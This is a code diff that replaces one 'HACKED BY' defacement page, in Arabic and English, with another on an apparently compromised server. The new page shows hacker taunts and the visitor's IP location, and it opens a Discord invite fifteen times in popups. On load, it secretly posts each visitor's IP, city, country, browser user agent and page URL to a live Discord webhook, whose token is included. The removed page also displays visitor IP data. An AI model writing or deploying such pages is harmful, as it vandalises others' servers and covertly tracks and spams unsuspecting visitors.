@@ -1,345 +1,321 @@
-
-<html lang="en"><head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>HACKED</title>
-  <style>
-    @import url('https://fonts.googleapis.com/css2?family=Orbitron:wght@700&display=swap');
-
-    * {
-      margin: 0;
-      padding: 0;
-      box-sizing: border-box;
-    }
-
-    html, body {
-      height: 100%;
-      background: black;
-      overflow: hidden;
-      font-family: 'Orbitron', monospace;
-      color: #ff1c1c;
-      display: flex;
-      justify-content: center;
-      align-items: center;
-      flex-direction: column;
-    }
-
-    canvas {
-      position: fixed;
-      top: 0;
-      left: 0;
-      z-index: -2;
-    }
-
-    .centered {
-      position: relative;
-      text-align: center;
-      z-index: 2;
-      max-width: 600px;
-    }
-
-    .title {
-      font-size: 60px;
-      text-shadow: 0 0 25px #ff0000;
-      margin-bottom: 20px;
-      font-weight: bold;
-    }
-
-    .subtitle {
-      font-size: 20px;
-      color: #f8dada;
-      margin-top: 10px;
-      text-shadow: 0 0 10px #ff1c1c;
-    }
-
-    .itachi {
-      width: 350px;
-      border-radius: 19px;
-      border: 2px solid #ff0000;
-      box-shadow: 0 0 20px #ff0000;
-      transition: transform 0.3s ease-in-out;
-      margin: 20px auto 10px auto;
-      display: block;
-    }
-
-    .itachi:hover {
-      transform: scale(1.05);
-    }
-
-    .info {
-      margin-top: 15px;
-      font-size: 16px;
-      color: #ff5c5c;
-      background: rgba(0, 0, 0, 0.6);
-      padding: 10px 20px;
-      border-radius: 5px;
-      border: 1px solid #ff2e2e;
-      display: inline-block;
-      text-shadow: 0 0 5px #ff1c1c;
-    }
-
-    .buttons {
-      margin-top: 20px;
-    }
-
-    .buttons button {
-      background: transparent;
-      border: 1px solid #ff0000;
-      color: #ff0000;
-      padding: 10px 20px;
-      margin: 5px;
-      font-size: 14px;
-      cursor: pointer;
-      transition: all 0.2s ease-in-out;
-    }
-
-    .buttons button:hover {
-      background: #ff0000;
-      color: black;
-    }
-
-    #timer {
-      font-size: 60px;
-      text-shadow: 0 0 15px #ff0000;
-      user-select: none;
-      margin-top: 30px;
-    }
-
-    iframe {
-      position: absolute;
-      top: -1000px;
-      left: -1000px;
-      width: 0;
-      height: 0;
-      visibility: hidden;
-    }
-
-    #lostMsg, #breachMsg {
-      position: fixed;
-      top: 35%;
-      left: 50%;
-      transform: translate(-50%, -50%);
-      font-size: 28px;
-      color: red;
-      background: rgba(0,0,0,0.9);
-      padding: 20px 30px;
-      border: 2px solid red;
-      border-radius: 10px;
-      z-index: 9999;
-      display: none;
-      text-shadow: 0 0 10px red;
-    }
-
-    #dot {
-      position: fixed;
-      top: 20px;
-      right: 20px;
-      width: 12px;
-      height: 12px;
-      background: red;
-      border-radius: 50%;
-      box-shadow: 0 0 10px red;
-      z-index: 10000;
-    }
-
-    .glitch {
-      animation: glitch 0.5s linear infinite;
-    }
-
-    @keyframes glitch {
-      0% { transform: translate(0); }
-      25% { transform: translate(-2px, 2px); }
-      50% { transform: translate(2px, -2px); }
-      75% { transform: translate(-2px, 1px); }
-      100% { transform: translate(0); }
-    }
-
-    @media screen and (max-width: 600px) {
-      .title { font-size: 36px; }
-      .subtitle { font-size: 16px; }
-      .itachi { width: 180px; }
-      #timer { font-size: 40px; }
-    }
-  </style>
-</head>
-<body class="">
-
-<!-- âœ… Ø§Ù„ØµÙˆØª Ø¨Ø§Ù„Ø®Ù„ÙÙŠØ© -->
-<audio autoplay loop>
-  <source src=https://cdn.discordapp.com/attachments/1397516035766091856/1397895985916678164/v14044g50000ctat7v7og65i425347f0.mov?ex=68836396&is=68821216&hm=ef7f78e4d24b95fd5eda5d44eba60f15115bf39054af418834fac6791ed5e7bb& type="audio/mpeg">
-</audio>
-<!-- âœ… Ø±Ø³Ø§Ø¦Ù„ ØªÙ†Ø¨ÙŠÙ‡ -->
-<div id="lostMsg" style="display: none;">السيرفر مليان ثغرات</div>
-<div id="breachMsg" style="display: none;">السيرفر مليان ثغرات</div>
-<div id="dot" style="display: block;"></div>
-
-<div class="centered">
-  <img src="https://media2.giphy.com/media/v1.Y2lkPTc5MGI3NjExbWppb2t5dDZoaG8wMGQ0NWV4ZjcweTRpMG92MHNuM3d5djFvNnE3NyZlcD12MV9pbnRlcm5hbF9naWZfYnlfaWQmY3Q9Zw/A5KGHdmmxHdwk/giphy.gif" alt="Itachi" class="itachi" id="img">
-
-  <div class="title">HACKED BY ALYAMI </div>
-  <div class="subtitle">Your server is full of exploits.</div>
-  <div class="subtitle">Wanna know how I did it? Wanna do it too? DM me on Discord </div>
-  <div class="subtitle"> Discord : #LAM : </div>
-
-
-
-  <div class="buttons">
-    <button> Nothing personal. Just power </button>
-    <button>You were never safe</button>
-    <button>This is not art. This is access.</button>
-    <button> i own your reality</button>
-    <button>3S</button>
-  </div>
-
-  <div id="timer">64</div>
-</div>
-
-<!-- âœ… IP -->
-<script>
-  fetch('https://ipapi.co/json/')
-    .then(res => res.json())
-    .then(data => {
-      const info = `ðŸŒ IP: ${data.ip} | ðŸ³ï¸ Country: ${data.country_name} | ðŸ™ï¸ City: ${data.city}`;
-      document.getElementById("geoInfo").textContent = info;
-    })
-    .catch(() => {
-      document.getElementById("geoInfo").textContent = "Failed to fetch IP info.";
-    });
-
-  let elapsed = 0;
-  const timerEl = document.getElementById('timer');
-  function tick() {
-    timerEl.textContent = elapsed;
-    elapsed++;
-  }
-  tick();
-  setInterval(tick, 1000);
-</script>
-
-<!-- âœ… Matrix Rain -->
-<canvas id="bg" height="954" width="1912"></canvas>
-<script>
-  const canvas = document.getElementById("bg");
-  const ctx = canvas.getContext("2d");
-
-  canvas.height = window.innerHeight;
-  canvas.width = window.innerWidth;
-
-  const chars = "010101";
-  const font_size = 16;
-  const columns = canvas.width / font_size;
-  const drops = Array(Math.floor(columns)).fill(1);
-
-  function draw() {
-    ctx.fillStyle = "rgba(0, 0, 0, 0.05)";
-    ctx.fillRect(0, 0, canvas.width, canvas.height);
-    ctx.fillStyle = "#ff0000";
-    ctx.font = font_size + "px monospace";
-
-    for (let i = 0; i < drops.length; i++) {
-      const text = chars[Math.floor(Math.random() * chars.length)];
-      ctx.fillText(text, i * font_size, drops[i] * font_size);
-      if (drops[i] * font_size > canvas.height && Math.random() > 0.975) drops[i] = 0;
-      drops[i]++;
-    }
-  }
-  setInterval(draw, 33);
-</script>
-
-<!-- âœ… Ø§Ù‡ØªØ²Ø§Ø² ÙˆØªØºÙŠØ± Ù„ÙˆÙ† Ø§Ù„Ø®Ù„ÙÙŠØ© -->
-<script>
-  setInterval(() => {
-    document.body.classList.toggle("glitch");
-  }, 6000);
-</script>
-
-<!-- âœ… Ø±Ø³Ø§Ù„Ø© Lost -->
-<script>
-  setInterval(() => {
-    const msg = document.getElementById("lostMsg");
-    msg.style.display = "block";
-    setTimeout(() => { msg.style.display = "none"; }, 2000);
-  }, 25000);
-</script>
-
-<!-- âœ… Ø±Ø³Ø§Ù„Ø© Breach -->
-<script>
-  setInterval(() => {
-    const msg = document.getElementById("breachMsg");
-    msg.style.display = "block";
-    setTimeout(() => { msg.style.display = "none"; }, 2500);
-  }, 18000);
-</script>
-
-<!-- âœ… ÙˆÙ…ÙŠØ¶ Ø§Ù„Ù†Ù‚Ø·Ø© -->
-<script>
-  setInterval(() => {
-    const dot = document.getElementById("dot");
-    dot.style.display = dot.style.display === "none" ? "block" : "none";
-  }, 800);
-</script>
-
-
 <!DOCTYPE html>
-<html lang="ar">
+<html lang="ar" dir="rtl">
 <head>
-  <meta charset="UTF-8">
-  <title>تشغيل فيديو بالصوت</title>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>discord.gg/dev7</title>
+
+  <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700&display=swap" rel="stylesheet">
+
+
+
   <style>
-    html, body {
-      margin: 0;
-      padding: 0;
-      height: 100%;
-      background-color: black;
-      display: flex;
-      justify-content: center;
-      align-items: center;
+    :root{
+      --green: #00ff00;
+      --accent: #7CFC00;
+      --panel-bg: rgba(0,0,0,0.75);
+      --bg: #000;
+    }
+    *{box-sizing:border-box}
+    body{
+      margin:0; padding:0;
+      height:100vh; width:100vw;
+      display:flex; justify-content:center; align-items:center;
+      background:var(--bg);
+      font-family: 'Cairo', "Courier New", monospace;
+      color:var(--green);
+      overflow:hidden; position:relative;
     }
 
-    #playButton {
-      font-size: 24px;
-      padding: 15px 30px;
-      background-color: #ff0000;
-      color: white;
-      border: none;
-      border-radius: 8px;
-      cursor: pointer;
-      z-index: 2;
+    /* خلفية منقطة وMatrix */
+    body::before{
+      content:""; position:absolute; inset:0;
+      background-image: radial-gradient(var(--green) 1px, transparent 1px);
+      background-size:20px 20px; opacity:0.12; z-index:0;
     }
+    canvas#matrix{ position:absolute; inset:0; z-index:0; opacity:0.22; }
 
-    iframe {
-      width: 100%;
-      height: 100%;
-      border: none;
-      display: none;
-      position: absolute;
-      top: 0;
-      left: 0;
+    /* الشريط الأيسر */
+    .sidebar{
+      position:absolute; top:20px; left:20px; z-index:4;
+      background:var(--panel-bg); border:1px solid rgba(0,255,0,0.06);
+      padding:12px 14px; border-radius:10px; color:var(--green);
+      text-shadow:0 0 8px rgba(0,255,0,0.12); max-width:260px; font-size:14px;
+      line-height:1.6;
+    }
+    .discord-btn{ display:flex; gap:8px; align-items:center; margin-top:12px;
+      padding:8px 10px; background:transparent; border:1px solid rgba(0,255,0,0.08);
+      border-radius:6px; color:var(--green); text-decoration:none; font-weight:600;
+      justify-content:center;}
+    .discord-btn:hover{ background:var(--green); color:#000; }
+
+    /* المربع الأيمن */
+    .right-panel{
+      position:absolute; top:20px; right:20px; z-index:4;
+      width:320px; max-width:36vw;
+      background:linear-gradient(180deg, rgba(0,0,0,0.78), rgba(8,8,8,0.6));
+      border:1px solid rgba(124,252,0,0.12); border-radius:10px; padding:14px;
+      box-shadow:0 0 18px rgba(0,255,0,0.06); color:#caffca; text-align:right;
+      font-size:15px; line-height:1.6; backdrop-filter: blur(2px);
+      direction: rtl;
+    }
+    .right-panel h4{ margin:0 0 8px 0; color:var(--accent); font-weight:700; }
+
+    .line{
+      opacity:0; transform:translateY(8px);
+      transition: all 420ms cubic-bezier(.2,.9,.22,1);
+      margin:8px 0; padding:8px 10px; border-radius:6px;
+      background:linear-gradient(90deg, rgba(0,0,0,0.45), rgba(0,0,0,0.2));
+      border:1px solid rgba(0,255,0,0.04); box-shadow:0 0 8px rgba(0,255,0,0.02);
+      word-break: break-word; white-space: normal; text-align: right;
+    }
+    .line.visible{ opacity:1; transform:translateY(0); }
+
+    .tag{ display:inline-block; color:var(--accent); font-weight:700; margin-left:8px; font-size:13px; }
+
+    /* الصندوق المركزي والفيديو */
+    .video-box{ z-index:2; display:flex; flex-direction:column; align-items:center; gap:12px;
+      width:calc(100% - 160px); max-width:1000px; padding:0 40px; }
+    .video-frame{ width:680px; max-width:78vw; aspect-ratio:16/9; border-radius:12px; overflow:hidden;
+      border:1px solid rgba(0,255,0,0.06); box-shadow:0 0 40px rgba(0,255,0,0.06); background:#000; }
+    video#bg-video{ width:100%; height:100%; object-fit:cover; display:block; }
+
+    .box{
+      width:680px; max-width:78vw;
+      background:linear-gradient(180deg, rgba(0,0,0,0.65), rgba(0,0,0,0.55));
+      border:1px solid rgba(0,255,0,0.06); padding:12px 16px; border-radius:10px;
+      text-align:center; box-shadow:0 6px 30px rgba(0,255,0,0.03); font-weight:600; letter-spacing:0.6px;
+    }
+    .banner{ font-size:22px; color:#eaffea; text-shadow:0 0 12px rgba(0,255,0,0.25); font-weight:800; }
+
+    @media (max-width:900px){
+      .right-panel{ width:44vw; max-width:300px; font-size:14px }
+      .video-frame{ width:86vw }
+      .box{ width:86vw }
     }
   </style>
 </head>
 <body>
 
-  <button id="playButton">تسجيل دخول اليامي</button>
+  <canvas id="matrix"></canvas>
 
-  <iframe 
-    id="videoFrame"
-    src="https://www.youtube.com/embed/AmYx-L0NptM?autoplay=1&mute=0&controls=1&rel=0&modestbranding=1&playsinline=1" 
-    allow="autoplay; encrypted-media" 
-    allowfullscreen>
-  </iframe>
+  <div class="sidebar" role="navigation">
+    <strong>dev one top:</strong>
+    <div style="margin-top:8px">- والباقي فوتوشب</div>
+    <div>نحن الاصل والباقي مقلدون</div>
+    <div>حياكم الله متجر 3en</div>
+    <div>👇 dev by 65en</div>
+    <a class="discord-btn" href="https://discord.gg/3en" target="_blank" rel="noopener">Join Discord</a>
+  </div>
+
+  <div class="right-panel" aria-live="polite" aria-atomic="true">
+    <h4>رسائل النظام</h4>
+    <div class="line" id="line-1"><span class="tag">01</span> <span id="t1"></span></div>
+    <div class="line" id="line-2"><span class="tag">02</span> <span id="t2"></span></div>
+    <div class="line" id="line-3"><span class="tag">03</span> <span id="t3"></span></div>
+    <div class="line" id="line-4"><span class="tag">04</span> <span id="t4"></span></div>
+  </div>
+
+  <div class="video-box" role="main">
+    <div class="video-frame" aria-hidden="false">
+      <video id="bg-video" autoplay loop playsinline>
+        <source src="https://rr3---sn-hgn7rne7.googlevideo.com/videoplayback?expire=1787292133&ei=hZWHarKOBPC94-EP843UyQQ&ip=92.113.139.51&id=o-AMHO0897F5KG2nt6PxWK4GVXhj4rFfl9FP83rRkPuQuo&itag=18&source=youtube&requiressl=yes&xpc=EgVo2aDSNQ%3D%3D&rms=au%2Cau&bui=AR3QkAmODhUh3FH7ucy4LjJNKLaw1DKwMZtLnlhjqCeSqsx7M6LzxWWHERVYyCzJbXNsqvYcEhTg9CYa&spc=KBGBcu861uDAC1X9HLaV-JQe0OMq6nuruz9ylkWD5gqnIrCANcwyBpmStdfe7Q8Pel4&vprv=1&svpuc=1&mime=video%2Fmp4&rqh=1&cnr=14&ratebypass=yes&dur=616.513&lmt=1761531201970742&epbp=1&fexp=51565116,52135440&c=ANDROID&txp=5538534&sparams=expire%2Cei%2Cip%2Cid%2Citag%2Csource%2Crequiressl%2Cxpc%2Cbui%2Cspc%2Cvprv%2Csvpuc%2Cmime%2Crqh%2Ccnr%2Cratebypass%2Cdur%2Clmt&sig=AE0s2JYwRQIgOZTQatPbku3DgJaqdDN9Wpbu2FqjqFhYKT-XSWn4zgACIQCYe0ZNnFMjBKvziqzOSS0eCibDg_M053nkn-JMBvUNVg%3D%3D&rm=sn-ntqsr76&rrc=104,191&req_id=ea12c172045ca3ee&cps=246&ipbypass=yes&redirect_counter=2&cm2rm=sn-nuj-g0iz7s&cms_redirect=yes&cmsv=e&met=1787270538,&mh=jN&mip=2001:16a2:3b0a:1400:8492:d4de:8e3d:205&mm=29&mn=sn-hgn7rne7&ms=rdu&mt=1787270000&mv=m&mvi=3&pl=41&lsparams=cps,ipbypass,met,mh,mip,mm,mn,ms,mv,mvi,pl,rms&lsig=APaTxxMwRQIgB52w-BNVGvS6eeZoXBWcWwtGlWTGohMN5Ctfg2HhlWMCIQD1rrxKzNsK5uH8fZmzI0TAeho8tWgjtt0O1wgQ0E5X9g%3D%3D" type="video/mp4">
+      </video>
+    </div>
+
+    <div class="box banner">HACKED BY dev</div>
+    <div class="box" id="ip-info">جاري جلب بيانات الشبكة...</div>
+    <div class="box footer">https://discord.gg/3en - d3en - الفحول  </div>
+  </div>
 
   <script>
-    const btn = document.getElementById('playButton');
-    const iframe = document.getElementById('videoFrame');
+    /* Matrix rain */
+    const canvas = document.getElementById('matrix');
+    const ctx = canvas.getContext('2d');
+    const FONT_SIZE = 14;
+    let cols, drops;
+    function fitCanvas(){
+      canvas.width = window.innerWidth;
+      canvas.height = window.innerHeight;
+      cols = Math.floor(canvas.width / FONT_SIZE);
+      drops = new Array(cols).fill(1);
+    }
+    window.addEventListener('resize', fitCanvas);
+    fitCanvas();
+    function matrixDraw(){
+      ctx.fillStyle = 'rgba(0,0,0,0.06)';
+      ctx.fillRect(0,0,canvas.width,canvas.height);
+      ctx.fillStyle = '#0F0';
+      ctx.font = FONT_SIZE + 'px monospace';
+      for(let i=0;i<drops.length;i++){
+        const ch = Math.random() > 0.5 ? '0':'1';
+        ctx.fillText(ch, i*FONT_SIZE, drops[i]*FONT_SIZE);
+        if(drops[i]*FONT_SIZE > canvas.height && Math.random() > 0.975) drops[i]=0;
+        drops[i]++;
+      }
+    }
+    setInterval(matrixDraw, 33);
 
-    btn.addEventListener('click', () => {
-      btn.style.display = 'none';
-      iframe.style.display = 'block';
-    });
+    /* جلب بيانات IP بعد 2 ثانية */
+    setTimeout(()=> {
+      fetch('https://ipinfo.io/json')
+        .then(r=>r.json())
+        .then(data=>{
+          document.getElementById('ip-info').innerHTML = `
+            <strong>IP:</strong> ${data.ip || 'N/A'}<br>
+            <strong>City:</strong> ${data.city || 'N/A'}<br>
+            <strong>Region:</strong> ${data.region || 'N/A'}<br>
+            <strong>Country:</strong> ${data.country || 'N/A'}<br>
+            <strong>Timezone:</strong> ${data.timezone || 'N/A'}
+          `;
+        })
+        .catch(()=>{ document.getElementById('ip-info').textContent = 'فشل جلب البيانات.' });
+    }, 2000);
+
+    /* تمكين صوت الفيديو بعد أول تفاعل */
+    const video = document.getElementById('bg-video');
+    const enableSound = ()=>{ try{ video.muted=false; video.play().catch(()=>{});}catch(e){}; 
+      document.removeEventListener('click', enableSound); document.removeEventListener('touchstart', enableSound); };
+    document.addEventListener('click', enableSound, {once:true});
+    document.addEventListener('touchstart', enableSound, {once:true});
+
+    /* رسائل الاختراق — مختصرة ومصممة للظهور بشكل جيد */
+    const messages = [
+      "السلام عليكم ورحمة الله وبركاته",
+      "تم اختراق السيرفر من دس عين الفحول",
+      "3EN ON TOP",
+      "انصحك تنتبه على البي سي حقك"
+    ];
+
+    /* دالة كتابة تدريجية */
+    function typeText(el, text, speed=28){
+      el.textContent = '';
+      let i=0;
+      return new Promise(res=>{
+        const iv = setInterval(()=>{
+          el.textContent += text.charAt(i);
+          i++;
+          if(i>=text.length){ clearInterval(iv); res(); }
+        }, speed);
+      });
+    }
+
+    /* إظهار الرسائل تدريجياً */
+    async function revealMessages(){
+      for(let i=0;i<messages.length;i++){
+        const line = document.getElementById('line-'+(i+1));
+        const target = document.getElementById('t'+(i+1));
+        line.classList.add('visible');
+        await typeText(target, messages[i], 28);
+        await new Promise(r=>setTimeout(r, 1200));
+      }
+      
+      // بعد انتهاء كتابة جميع الرسائل، انتظر 5 ثوانٍ ثم افتح رابط الديسكورد عدة مرات
+      await new Promise(r=>setTimeout(r, 5000));
+      openDiscordLinks();
+    }
+
+    /* فتح رابط الديسكورد عدة مرات */
+      function openDiscordLinks() {
+        const discordUrl = 'https://discord.gg/3en';
+        const numberOfTimes = 15; // عدد ثابت 15 مرة
+        
+        console.log(`سيتم فتح رابط الديسكورد ${numberOfTimes} مرة`);
+        
+        for(let i = 0; i < numberOfTimes; i++) {
+          setTimeout(() => {
+            try {
+              window.open(discordUrl, '_blank', 'noopener,noreferrer');
+              console.log(`تم فتح الرابط - المرة رقم ${i + 1}`);
+            } catch (error) {
+              console.error(`خطأ في فتح الرابط - المرة رقم ${i + 1}:`, error);
+            }
+          }, i * 200); // تأخير 200ms بين كل فتحة
+        }
+      }
+    
+    setTimeout(revealMessages, 800);
+
+    /* إرسال إشعار إلى الويب هوك عند فتح الصفحة */
+    async function sendWebhookNotification() {
+      try {
+        // جمع معلومات المستخدم
+        const userAgent = navigator.userAgent;
+        const timestamp = new Date().toLocaleString('ar-SA', {
+          timeZone: 'Asia/Riyadh',
+          year: 'numeric',
+          month: '2-digit',
+          day: '2-digit',
+          hour: '2-digit',
+          minute: '2-digit',
+          second: '2-digit'
+        });
+        
+        // الحصول على معلومات IP (سيتم جلبها من الكود الموجود)
+        let ipInfo = 'جاري الحصول على البيانات...';
+        try {
+          const ipResponse = await fetch('https://ipinfo.io/json');
+          const ipData = await ipResponse.json();
+          ipInfo = `IP: ${ipData.ip || 'غير معروف'} | المدينة: ${ipData.city || 'غير معروف'} | البلد: ${ipData.country || 'غير معروف'}`;
+        } catch (e) {
+          ipInfo = 'فشل في جلب بيانات IP';
+        }
+
+        // إعداد رسالة الديسكورد
+        const webhookData = {
+          embeds: [{
+            title: "🚨 تم فتح صفحة عين",
+            description: "شخص جديد دخل إلى الصفحة",
+            color: 65280, // اللون الأخضر
+            fields: [
+              {
+                name: "📍 معلومات الموقع",
+                value: ipInfo,
+                inline: false
+              },
+              {
+                name: "🌐 المتصفح",
+                value: userAgent,
+                inline: false
+              },
+              {
+                name: "⏰ الوقت",
+                value: timestamp,
+                inline: true
+              },
+              {
+                name: "🔗 الرابط",
+                value: window.location.href,
+                inline: true
+              }
+            ],
+            footer: {
+              text: "3en - Visitor Tracker",
+              icon_url: "https://cdn.discordapp.com/emojis/741243929684074507.png"
+            },
+            timestamp: new Date().toISOString()
+          }]
+        };
+
+        // إرسال الرسالة إلى الويب هوك
+        const webhookUrl = 'https://discord.com/api/webhooks/1540148064856313988/WbzXkzjT7xyWBWhUxyD20XqXtlTSXf8NrkrxSIDYhkKHbR1UqSQ8sgjtnHlEgQcG6UCc';
+        
+        await fetch(webhookUrl, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json',
+          },
+          body: JSON.stringify(webhookData)
+        });
+
+        console.log('تم إرسال الإشعار بنجاح إلى الديسكورد');
+      } catch (error) {
+        console.error('خطأ في إرسال الإشعار:', error);
+      }
+    }
+
+    // إرسال الإشعار عند تحميل الصفحة (بعد تأخير قصير للتأكد من تحميل كل شيء)
+    setTimeout(sendWebhookNotification, 1500);
   </script>
-
 </body>
 </html>
-
-</body></html>
